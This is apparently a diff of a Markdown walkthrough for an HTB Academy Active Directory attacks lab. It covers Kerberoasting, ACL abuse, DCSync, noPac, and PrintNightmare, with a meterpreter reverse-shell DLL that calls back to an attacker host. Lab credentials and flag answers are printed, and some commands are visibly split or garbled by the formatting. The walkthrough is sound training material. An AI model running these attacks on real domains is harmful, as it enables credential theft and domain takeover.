+$serviceAccount = Get-DomainObject -LDAPFilter "(servicePrincipalName=$spn)"
 
-\# Output the service account details
+# Output the service account details
 $serviceAccount | select samAccountName
+```
 In this script we are checking what is the service account is associated with the
 SPN 'vmware/inlanefreight.local'.
 
 
-Question: Crack the password for this account and submit it as your answer.
-Answer: Virtual01
-Method: we will use the powershell commands:
-```bash
+> **Lab Question**: Crack the password for this account and submit it as your answer.
+>
+> **Flag / Answer**: `Virtual01`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will use the powershell commands:
+```powershell
 Import-Module .\PowerView.ps1
-```
 $user = "svc_vmwaresso"
 $outputFile = "outputfile.txt"
 
-$spnTicket = Get-DomainUser -Identity $user | Get-
-DomainSPNTicket -Format Hashcat
+$spnTicket = Get-DomainUser -Identity $user | Get-DomainSPNTicket -Format Hashcat
 
 $hash = $spnTicket.Hash
 $hash | Out-File -FilePath $outputFile
+```
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p027_01.jpg)
-*_Figure 27.1 — Lab execution and output verification (Page 27)_*
+*Figure 27.1 — Lab execution and output verification (Page 27)*
 
 
 We are doing here the process we did with GetUserSPNs in Linux-Kerberoasting
 section.
 The key command in the script above is:
+
+```powershell
 Get-DomainUser -Identity $user | Get-DomainSPNTicket -Format
+```
+
 Hashcat
 Which get the SPN user's ('svc_vmwaresso' from the previous question) TGS
 ticket, and extracts the has with:
 $hash = $spnTicket.Hash
 This command – and outputs it to a file:
 
-Lets take a look at the file:
+Let's take a look at the file:
 
 Now the content of which, we take back to our pwnbox machine for hashcat.
 I will skip the process of that as it was thoroughly covered in the Linux
@@ -911,13 +977,13 @@ however the hash will be displayed with many spaces, so we can clean it up
 here (or the correct linux 'sed' or 'tr' commands) and the proceed from here. *
 
 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p028_01.jpg)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p028_02.png)
-*_Figure 28.2 — Lab execution and output verification (Page 28)_*
+*Figure 28.2 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.3 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p028_03.jpg)
-*_Figure 28.3 — Lab execution and output verification (Page 28)_*
+*Figure 28.3 — Lab execution and output verification (Page 28)*
 
 
 ### Access Control List (ACL) Abuse Primer
@@ -932,10 +998,14 @@ here (or the correct linux 'sed' or 'tr' commands) and the proceed from here. *
 "Discretionary Access Control List (DACL) - defines which security principals are
 granted or denied access to an object."
 
-Question: Which ACE entry can be leveraged to perform a targeted
-Kerberoasting attack?
-Answer: GenericAll
-Method: "GenericAll - this grants us full control over a target object. Again, depending
+> **Lab Question**: Which ACE entry can be leveraged to perform a targeted Kerberoasting attack?
+>
+> **Flag / Answer**: `GenericAll`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+"GenericAll - this grants us full control over a target object. Again, depending
 on if this is granted over a user or group, we could modify group membership, force
 change a password, or perform a targeted Kerberoasting attack."
 
@@ -951,13 +1021,15 @@ change a password, or perform a targeted Kerberoasting attack."
 
 First, we will xfreerdp login to our target Windows machine.
 Then we will run the powershell commands:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
-```
 $sid = Convert-NameToSid wley
+```
 
-Get-DomainObjectACL -Identity * | ? {$_.SecurityIdentifier -
-eq $sid}
+```powershell
+Get-DomainObjectACL -Identity * | ? {$_.SecurityIdentifier -eq $sid}
+```
+
 Now the second command gets the user 'wley' sid (security ID). The third
 command execution retrieves the Access Control Lists (ACLs) for all objects,
 however it filters the results for the object with the provided (this case 'wley')
@@ -969,14 +1041,14 @@ allows us to determine the object's ACE rights.
 Now that we have that – we proceed with the powershell:
 $guid = "00299570-246d-11d0-a768-00aa006e0529"
 
-Get-ADObject -SearchBase "CN=Extended-Rights,$((Get-
-ADRootDSE).ConfigurationNamingContext)" -LDAPFilter
-"(rightsGuid=$guid)" -Properties * | Select-Object Name,
-DisplayName, DistinguishedName, rightsGuid | Format-List
+```powershell
+Get-ADObject -SearchBase "CN=Extended-Rights,$((Get-ADRootDSE).ConfigurationNamingContext)" -LDAPFilter "(rightsGuid=$guid)" -Properties * | Select-Object Name, DisplayName, DistinguishedName, rightsGuid | Format-List
+```
+
 In this command we inspect the ACE guid we obtained:
 
 ![Figure 30.1 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p030_01.jpg)
-*_Figure 30.1 — Lab execution and output verification (Page 30)_*
+*Figure 30.1 — Lab execution and output verification (Page 30)*
 
 
 > **Lab Question (Page 31)**: What flag can we use with PowerView to show us the ObjectAceType in a human-readable format during our enumeration?
@@ -988,20 +1060,22 @@ In this command we inspect the ACE guid we obtained:
 
 Let's run the 'Get-DomainObjectACL' again, but this time with the
 'ResolveGUIDs' flag:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
-```
 $sid = Convert-NameToSid wley
+```
 
-Get-DomainObjectACL -ResolveGUIDs -Identity * | ?
-{$_.SecurityIdentifier -eq $sid}
+```powershell
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ? {$_.SecurityIdentifier -eq $sid}
+```
+
 And the 'ObejectAceType' format is human-readable:
 
 ![Figure 31.1 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p031_01.jpg)
-*_Figure 31.1 — Lab execution and output verification (Page 31)_*
+*Figure 31.1 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p031_02.jpg)
-*_Figure 31.2 — Lab execution and output verification (Page 31)_*
+*Figure 31.2 — Lab execution and output verification (Page 31)*
 
 
 > **Lab Question (Page 32)**: What privileges does the user damundsen have over the Help Desk Level 1 group?
@@ -1011,14 +1085,15 @@ And the 'ObejectAceType' format is human-readable:
 
 #### Technical Methodology & Exploit Execution:
 
-lets perform the same process we used on 'wley'user:
-```bash
+let's perform the same process we used on 'wley'user:
+```powershell
 Import-Module .\PowerView.ps1
-```
 $sid = Convert-NameToSid damundsen
+```
 
-Get-DomainObjectACL -Identity * | ? {$_.SecurityIdentifier -
-eq $sid}
+```powershell
+Get-DomainObjectACL -Identity * | ? {$_.SecurityIdentifier -eq $sid}
+```
 
 
 *note – execution time for 'damundsen' user might take some time, 15-40
@@ -1035,7 +1110,7 @@ resource-based constrained delegation attack which is outside the scope of this
 module.'
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p032_01.jpg)
-*_Figure 32.1 — Lab execution and output verification (Page 32)_*
+*Figure 32.1 — Lab execution and output verification (Page 32)*
 
 
 > **Lab Question (Page 33)**: Using the skills learned in this section, enumerate the ActiveDirectoryRights that the user forend has over the user dpayne (Dagmar Payne).
@@ -1045,18 +1120,20 @@ module.'
 
 #### Technical Methodology & Exploit Execution:
 
-lets run the same command from before, on 'forend':
-```bash
+let's run the same command from before, on 'forend':
+```powershell
 Import-Module .\PowerView.ps1
-```
 $sid = Convert-NameToSid forend
+```
 
-Get-DomainObjectACL -Identity * | ? {$_.SecurityIdentifier -
-eq $sid}
+```powershell
+Get-DomainObjectACL -Identity * | ? {$_.SecurityIdentifier -eq $sid}
+```
+
 And look for the property 'ActiveDirectoryRights':
 
 ![Figure 33.1 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p033_01.jpg)
-*_Figure 33.1 — Lab execution and output verification (Page 33)_*
+*Figure 33.1 — Lab execution and output verification (Page 33)*
 
 
 > **Lab Question (Page 34)**: What is the ObjectAceType of the first right that the forend user has over the GPO Management group? (two words in the format Word-Word)
@@ -1067,13 +1144,13 @@ And look for the property 'ActiveDirectoryRights':
 #### Technical Methodology & Exploit Execution:
 
 we will run the script:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
-```
-Step 1: Convert the user 'forend' to their SID
+# Step 1: Convert the user 'forend' to their SID
 $forendSid = Convert-NameToSid "forend"
 
-\# Step 2: Convert the 'GPO Management' group to its
+# Step 2: Convert the 'GPO Management' group to its
+```
 distinguished name
 $gpoManagement = Get-DomainGroup -Identity "GPO Management"
 | Select-Object -ExpandProperty DistinguishedName
@@ -1100,7 +1177,7 @@ those which apply for 'forend' user – and return from the result the
 'ObjectAceType' of the first right.
 
 ![Figure 34.1 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p034_01.jpg)
-*_Figure 34.1 — Lab execution and output verification (Page 34)_*
+*Figure 34.1 — Lab execution and output verification (Page 34)*
 
 
 ### ACL Abuse Tactics
@@ -1128,12 +1205,14 @@ y', $SecPassword)
 $damundsenPassword = ConvertTo-SecureString
 'Jonsnow<3Yigritte' -AsPlainText -Force
 
-```bash
+```powershell
 Import-Module .\PowerView.ps1
 ```
 
-Set-DomainUserPassword -Identity damundsen -AccountPassword
-$damundsenPassword -Credential $Cred -Verbose
+```powershell
+Set-DomainUserPassword -Identity damundsen -AccountPassword $damundsenPassword -Credential $Cred -Verbose
+```
+
 In the first and second command we create a new PSCredential object for
 'wley', with his password ('transporter@4') which we already obtained at
 earlier section of the module.
@@ -1144,7 +1223,7 @@ is using 'wley' privileges to reset 'damundsen' password – as it is already
 established that 'wley' is authorized to do so in previous sections.
 
 ![Figure 35.1 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p035_01.jpg)
-*_Figure 35.1 — Lab execution and output verification (Page 35)_*
+*Figure 35.1 — Lab execution and output verification (Page 35)*
 
 
 The next stage is to use 'damundsen' user (which we just got access to as we
@@ -1158,11 +1237,11 @@ $Cred2 = New-Object
 System.Management.Automation.PSCredential('INLANEFREIGHT\dam
 undsen', $SecPassword)
 
-Get-DomainGroupMember -Identity "Help Desk Level 1" | Select
-MemberName | findstr damundsen
+```powershell
+Get-DomainGroupMember -Identity "Help Desk Level 1" | Select MemberName | findstr damundsen
 
-Add-DomainGroupMember -Identity 'Help Desk Level 1' -Members
-'damundsen' -Credential $Cred2 -Verbose
+Add-DomainGroupMember -Identity 'Help Desk Level 1' -Members 'damundsen' -Credential $Cred2 -Verbose
+```
 In the first and second command we create new PSCredential object for
 'damundsen' (just as we did for 'wley').
 In the third command we request all Members of the group 'Help Desk Level 1',
@@ -1172,19 +1251,23 @@ And in the fourth command we add 'damundsen' to the group:
 
 We can observe the third command in the picture did not return anyoutput –
 as 'damundsen' for that moment was not a member of the group.
-Now lets run the command again to confirm his addition to the group:
+Now let's run the command again to confirm his addition to the group:
 
 
 Now we have a user we control on 'Help Desk Level 1' group.
 If we run:
+
+```powershell
 Get-DomainGroup -Identity "Help Desk Level 1" | select
+```
+
 memberof
 
 ![Figure 36.1 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p036_01.jpg)
-*_Figure 36.1 — Lab execution and output verification (Page 36)_*
+*Figure 36.1 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.2 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p036_02.jpg)
-*_Figure 36.2 — Lab execution and output verification (Page 36)_*
+*Figure 36.2 — Lab execution and output verification (Page 36)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1197,17 +1280,19 @@ DomainObject to create a susceptible SPN (Service Principal name) to
 Kerberoasting attack (just like we did in the Kerberoasting section of this
 module) for 'adunn'.
 We will use the following command:
-Set-DomainObject -Credential $Cred2 -Identity adunn -SET
-@{serviceprincipalname='notahacker/LEGIT'} -Verbose
+
+```powershell
+Set-DomainObject -Credential $Cred2 -Identity adunn -SET @{serviceprincipalname='notahacker/LEGIT'} -Verbose
+```
 
 ![Figure 37.1 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p037_01.jpg)
-*_Figure 37.1 — Lab execution and output verification (Page 37)_*
+*Figure 37.1 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p037_02.jpg)
-*_Figure 37.2 — Lab execution and output verification (Page 37)_*
+*Figure 37.2 — Lab execution and output verification (Page 37)*
 
 
-It worked. Now lets proceed with the kerberoasting attack.
+It worked. Now let's proceed with the kerberoasting attack.
 We will use the same commands sequence we used for 'Kerberoasting –
 Windows' section:
 $user = "adunn"
@@ -1220,9 +1305,9 @@ $hash = $spnTicket.Hash
 $hash | Out-File -FilePath $outputFile
 
 
-Lets check the output file:
+Let's check the output file:
 
-Here it is, now lets take the content to pwnbox, and run 'hashcat' on it as we
+Here it is, now let's take the content to pwnbox, and run 'hashcat' on it as we
 did in previous times (reminder – the hashcat command for kerberoasting
 hashes is 13100:
 ```bash
@@ -1234,16 +1319,16 @@ and 'rockyou.txt' is of course our usual wordlist which can be downloaded
 here):
 
 ![Figure 38.1 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p038_01.jpg)
-*_Figure 38.1 — Lab execution and output verification (Page 38)_*
+*Figure 38.1 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.2 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p038_02.png)
-*_Figure 38.2 — Lab execution and output verification (Page 38)_*
+*Figure 38.2 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.3 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p038_03.png)
-*_Figure 38.3 — Lab execution and output verification (Page 38)_*
+*Figure 38.3 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.4 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p038_04.jpg)
-*_Figure 38.4 — Lab execution and output verification (Page 38)_*
+*Figure 38.4 — Lab execution and output verification (Page 38)*
 
 
 ### DCSync
@@ -1260,12 +1345,14 @@ machine called 'MS01', and Linux machine called 'Attack01'.
 For this question we will need the Windows machine only so we log into the
 Windows target 'MS01' machine.
 We will run the powershell commands:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
 ```
 
-Get-ADUser -Filter {userAccountControl -band 128} -
-Properties userAccountControl | Select-Object
+```powershell
+Get-ADUser -Filter {userAccountControl -band 128} -Properties userAccountControl | Select-Object
+```
+
 SamAccountName, userAccountControl
 
 
@@ -1273,13 +1360,16 @@ We can observe 2 users – 'proxyagent' whom was used for the section
 demonstration, and 'syncron' – whom is the 'another user'.
 *Or alternatively we can use this command (after Module-Import) – however it
 is less efficient:
-Get-DomainUser -Identity * | ? {$_.useraccountcontrol -like
-'*ENCRYPTED_TEXT_PWD_ALLOWED*'} |select
+
+```powershell
+Get-DomainUser -Identity * | ? {$_.useraccountcontrol -like '*ENCRYPTED_TEXT_PWD_ALLOWED*'} |select
+```
+
 samaccountname,useraccountcontrol
 *
 
 ![Figure 39.1 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p039_01.jpg)
-*_Figure 39.1 — Lab execution and output verification (Page 39)_*
+*Figure 39.1 — Lab execution and output verification (Page 39)*
 
 
 > **Lab Question (Page 40)**: What is this user's cleartext password?
@@ -1291,10 +1381,14 @@ samaccountname,useraccountcontrol
 
 now we will log to the target Linux target 'Attack01'machine:
 We will run the sequence of commands:
-touch output.txt
 
-secretsdump.py -outputfile inlanefreight_hashes -just-dc
-INLANEFREIGHT/adunn@172.16.5.5 > output.txt
+```bash
+touch output.txt
+```
+
+```bash
+secretsdump.py -outputfile inlanefreight_hashes -just-dc INLANEFREIGHT/adunn@172.16.5.5 > output.txt
+```
 
 ```bash
 cat output.txt | grep CLEARTEXT
@@ -1305,18 +1399,21 @@ The tool will extract plaintext password from the NTLM:
 
 We take Syncron's password.
 *Another method is to run
-secretsdump.py -outputfile inlanefreight_hashes -just-dc
-INLANEFREIGHT/adunn@172.16.5.5
+
+```bash
+secretsdump.py -outputfile inlanefreight_hashes -just-dc INLANEFREIGHT/adunn@172.16.5.5
+```
+
 directly, then cat the clear text passwords from 'cat
 inlanefreight_hashes.ntds.cleartext':
 
 However personally I prefer the first method as it doesn't floods the terminal. *
 
 ![Figure 40.1 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p040_01.png)
-*_Figure 40.1 — Lab execution and output verification (Page 40)_*
+*Figure 40.1 — Lab execution and output verification (Page 40)*
 
 ![Figure 40.2 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p040_02.jpg)
-*_Figure 40.2 — Lab execution and output verification (Page 40)_*
+*Figure 40.2 — Lab execution and output verification (Page 40)*
 
 
 > **Lab Question (Page 41)**: Perform a DCSync attack and submit the NTLM hash for the khartsfield user as your answer.
@@ -1329,7 +1426,11 @@ However personally I prefer the first method as it doesn't floods the terminal. 
 we will use the combination of 'runas' and 'Mimikatz' on the
 Windows target machine:
 We will start by entering the command:
+
+```powershell
 runas /netonly /user:INLANEFREIGHT\adunn powershell
+```
+
 to open a powershell with 'adunn' privileges:
 
 We are requested to enter password – 'SyncMaster757'.
@@ -1348,13 +1449,13 @@ data, on the target domain 'INLANEFREIGHT.LOCAL' and the target user
 'khartsfield'.
 
 ![Figure 41.1 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p041_01.jpg)
-*_Figure 41.1 — Lab execution and output verification (Page 41)_*
+*Figure 41.1 — Lab execution and output verification (Page 41)*
 
 ![Figure 41.2 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p041_02.png)
-*_Figure 41.2 — Lab execution and output verification (Page 41)_*
+*Figure 41.2 — Lab execution and output verification (Page 41)*
 
 ![Figure 41.3 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p041_03.png)
-*_Figure 41.3 — Lab execution and output verification (Page 41)_*
+*Figure 41.3 — Lab execution and output verification (Page 41)*
 
 
 and we have the result:
@@ -1362,14 +1463,16 @@ and we have the result:
 * The entire section (DCSync) works because it already established that 'adunn'
 has DCSync rights.
 It can be confirmed with the commands
-```bash
+```powershell
 Import-Module .\PowerView.ps1
-```
 
 $adunnsid = Convert-NameToSid adunn
+```
 
-Get-DomainObjectACL -ResolveGUIDs -Identity * | ?
-{$_.SecurityIdentifier -eq $adunnsid} -Verbose
+```powershell
+Get-DomainObjectACL -ResolveGUIDs -Identity * | ? {$_.SecurityIdentifier -eq $adunnsid} -Verbose
+```
+
 The result shows that 'adunn' has:
 DS-Replication-Get-Changes-In-Filtered-Set:
 
@@ -1381,16 +1484,16 @@ Which allow replication of sensitive data to a 'simulated' Domain Controller in
 order to retrieve the sensitive data there. *
 
 ![Figure 42.1 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p042_01.jpg)
-*_Figure 42.1 — Lab execution and output verification (Page 42)_*
+*Figure 42.1 — Lab execution and output verification (Page 42)*
 
 ![Figure 42.2 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p042_02.jpg)
-*_Figure 42.2 — Lab execution and output verification (Page 42)_*
+*Figure 42.2 — Lab execution and output verification (Page 42)*
 
 ![Figure 42.3 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p042_03.png)
-*_Figure 42.3 — Lab execution and output verification (Page 42)_*
+*Figure 42.3 — Lab execution and output verification (Page 42)*
 
 ![Figure 42.4 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p042_04.png)
-*_Figure 42.4 — Lab execution and output verification (Page 42)_*
+*Figure 42.4 — Lab execution and output verification (Page 42)*
 
 
 ### Privileged Access
@@ -1417,13 +1520,10 @@ MATCH p1=shortestPath((u1:User)-[r1:MemberOf*1..]->(g1:Group)) MATCH
 p2=(u1)-[:CanPSRemote*1..]->(c:Computer) RETURN p2
 the query looks for what users can 'CanPSRemote' to what hosts:
 
-We can observe on the Graph that the other user that can 'CanPSRemote' to a
-```bash
-host is 'bdavis' (in addition to 'FOREND' which serves as the module example).
-```
+We can observe on the Graph that the other user that can 'CanPSRemote' to a host is 'bdavis' (in addition to 'FOREND' which serves as the module example).
 
 ![Figure 43.1 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p043_01.jpg)
-*_Figure 43.1 — Lab execution and output verification (Page 43)_*
+*Figure 43.1 — Lab execution and output verification (Page 43)*
 
 
 > **Lab Question (Page 44)**: What host can this user access via WinRM? (just the computer name)
@@ -1438,13 +1538,14 @@ observing the result graph from last question:
 However this time on the other side of the edge – we can observe that BDAVIS
 can WinRM to 'ACADEMY-EA-DC01'.
 
-Question: Leverage SQLAdmin rights to authenticate to the ACADEMY-EA-DB01
-```bash
-host (172.16.5.150). Submit the contents of the flag at
-```
-C:\Users\damundsen\Desktop\flag.txt.
-Answer: 1m_the_sQl_@dm1n_n0w!
-Method: first of all – lets confirm the provided user by the module –
+> **Lab Question**: Leverage SQLAdmin rights to authenticate to the ACADEMY-EA-DB01 ```bash host (172.16.5.150). Submit the contents of the flag at ``` C:\Users\damundsen\Desktop\flag.txt.
+>
+> **Flag / Answer**: `1m_the_sQl_@dm1n_n0w!`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+First of all – let's confirm the provided user by the module –
 'damundsen' can SQL connect to DB01, we will use the BloodHound query:
 MATCH p1=shortestPath((u1:User)-[r1:MemberOf*1..]->(g1:Group)) MATCH
 p2=(u1)-[:SQLAdmin*1..]->(c:Computer) RETURN p2
@@ -1452,16 +1553,17 @@ p2=(u1)-[:SQLAdmin*1..]->(c:Computer) RETURN p2
 We do have a possible connection.
 
 ![Figure 44.1 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p044_01.jpg)
-*_Figure 44.1 — Lab execution and output verification (Page 44)_*
+*Figure 44.1 — Lab execution and output verification (Page 44)*
 
 ![Figure 44.2 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p044_02.png)
-*_Figure 44.2 — Lab execution and output verification (Page 44)_*
+*Figure 44.2 — Lab execution and output verification (Page 44)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-mssqlclient.py INLANEFREIGHT/DAMUNDSEN@172.16.5.150 -
-windows-auth
+```bash
+mssqlclient.py INLANEFREIGHT/DAMUNDSEN@172.16.5.150 -windows-auth
+```
 we will be requested to enter password:
 
 We enter the password provided for us by the module.
@@ -1480,13 +1582,13 @@ will enable it. *
 *Note – I also tried to use 'Get-SQLQuery' for Powershell but it didn't work. *
 
 ![Figure 45.1 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p045_01.jpg)
-*_Figure 45.1 — Lab execution and output verification (Page 45)_*
+*Figure 45.1 — Lab execution and output verification (Page 45)*
 
 ![Figure 45.2 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p045_02.jpg)
-*_Figure 45.2 — Lab execution and output verification (Page 45)_*
+*Figure 45.2 — Lab execution and output verification (Page 45)*
 
 ![Figure 45.3 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p045_03.jpg)
-*_Figure 45.3 — Lab execution and output verification (Page 45)_*
+*Figure 45.3 — Lab execution and output verification (Page 45)*
 
 
 ### Bleeding Edge Vulnerabilities
@@ -1505,22 +1607,23 @@ privilege escalation from any standard domain user to Domain Admin level access 
 single command. Here is a quick breakdown of what each CVE provides regarding this
 vulnerability.'
 
-Question: Apply what was taught in this section to gain a shell on DC01. Submit
-the contents of flag.txt located in the DailyTasks directory on the
-Administrator's desktop.
-Answer: D0ntSl@ckonN0P@c!
-Method: Method 1: First, we login to the target Linux 'ATTACK-01' machine.
+> **Lab Question**: Apply what was taught in this section to gain a shell on DC01. Submit the contents of flag.txt located in the DailyTasks directory on the Administrator's desktop.
+>
+> **Flag / Answer**: `D0ntSl@ckonN0P@c!`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+Method 1: First, we login to the target Linux 'ATTACK-01' machine.
 Then, we will use noPac:
 According to the section instructions – the tool is located at '/opt/noPac':
 
 So, we run the command:
 ```bash
-sudo python3 /opt/noPac/noPac.py
+sudo python3 /opt/noPac/noPac.py INLANEFREIGHT.LOCAL/forend:Klmcargo2 -dc-ip 172.16.5.5  -dc-
 ```
-INLANEFREIGHT.LOCAL/forend:Klmcargo2 -dc-ip 172.16.5.5  -dc-
 ```bash
-host ACADEMY-EA-DC01 -shell --impersonate administrator -
-use-ldap
+host ACADEMY-EA-DC01 -shell --impersonate administrator -use-ldap
 ```
 what the command does is using the 2 vulnerabilities above: 'CVE-2021-42278'
 - a bypass vulnerability that allows potential attackers to impersonate a domain
@@ -1533,27 +1636,31 @@ The combination of the 2 vulnerabilities allows an attacker to change the
 42278) – then, the attacker requests the Kerberos ticket (TGT) under the
 
 ![Figure 46.1 — Lab execution and output verification (Page 46)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p046_01.png)
-*_Figure 46.1 — Lab execution and output verification (Page 46)_*
+*Figure 46.1 — Lab execution and output verification (Page 46)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 type C:\Users\Administrator\Desktop\DailyTasks\flag.txt
+```
 
 ![Figure 47.1 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p047_01.png)
-*_Figure 47.1 — Lab execution and output verification (Page 47)_*
+*Figure 47.1 — Lab execution and output verification (Page 47)*
 
 ![Figure 47.2 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p047_02.jpg)
-*_Figure 47.2 — Lab execution and output verification (Page 47)_*
+*Figure 47.2 — Lab execution and output verification (Page 47)*
 
 ![Figure 47.3 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p047_03.jpg)
-*_Figure 47.3 — Lab execution and output verification (Page 47)_*
+*Figure 47.3 — Lab execution and output verification (Page 47)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-msfvenom -p windows/x64/meterpreter/reverse_tcp
-LHOST=172.16.5.225 LPORT=8080 -f dll > backupscript.dll
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=172.16.5.225 LPORT=8080 -f dll > backupscript.dll
+```
+
 when done, we will have an output file called 'backupscript.dll':
 
 *I've already hardcoded the 'ATTACK01' IP address ('172.16.5.225') and port
@@ -1572,32 +1679,30 @@ the username is 'htb-student':
 Then move/copy the payload 'backupscript.dll' to the 'shared_folder':
 
 ![Figure 48.1 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p048_01.jpg)
-*_Figure 48.1 — Lab execution and output verification (Page 48)_*
+*Figure 48.1 — Lab execution and output verification (Page 48)*
 
 ![Figure 48.2 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p048_02.jpg)
-*_Figure 48.2 — Lab execution and output verification (Page 48)_*
+*Figure 48.2 — Lab execution and output verification (Page 48)*
 
 ![Figure 48.3 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p048_03.jpg)
-*_Figure 48.3 — Lab execution and output verification (Page 48)_*
+*Figure 48.3 — Lab execution and output verification (Page 48)*
 
 
 #### Technical Methodology & Exploit Execution:
 
 ```bash
-sudo python3 /opt/CVE-2021-1675/CVE-2021-1675.py
+sudo python3 /opt/CVE-2021-1675/CVE-2021-1675.py inlanefreight.local/forend:Klmcargo2@172.16.5.5 '\\172.16.5.225\shared_folder\backupscript.dll'
 ```
-inlanefreight.local/forend:Klmcargo2@172.16.5.5
-'\\172.16.5.225\shared_folder\backupscript.dll'
 *command assumes the target is 'DC01' whose IP is '172.16.5.5'. its also using
 'forend:Klmcargo2' credentials *
 *Also – command assumes CVE-2021-1675 is preinstalled on the target
 machine. *
 
 ![Figure 49.1 — Lab execution and output verification (Page 49)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p049_01.jpg)
-*_Figure 49.1 — Lab execution and output verification (Page 49)_*
+*Figure 49.1 — Lab execution and output verification (Page 49)*
 
 ![Figure 49.2 — Lab execution and output verification (Page 49)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p049_02.jpg)
-*_Figure 49.2 — Lab execution and output verification (Page 49)_*
+*Figure 49.2 — Lab execution and output verification (Page 49)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1607,13 +1712,13 @@ cat C:/Users/Administrator/Desktop/DailyTasks/flag.txt
 ```
 
 ![Figure 50.1 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p050_01.jpg)
-*_Figure 50.1 — Lab execution and output verification (Page 50)_*
+*Figure 50.1 — Lab execution and output verification (Page 50)*
 
 ![Figure 50.2 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p050_02.jpg)
-*_Figure 50.2 — Lab execution and output verification (Page 50)_*
+*Figure 50.2 — Lab execution and output verification (Page 50)*
 
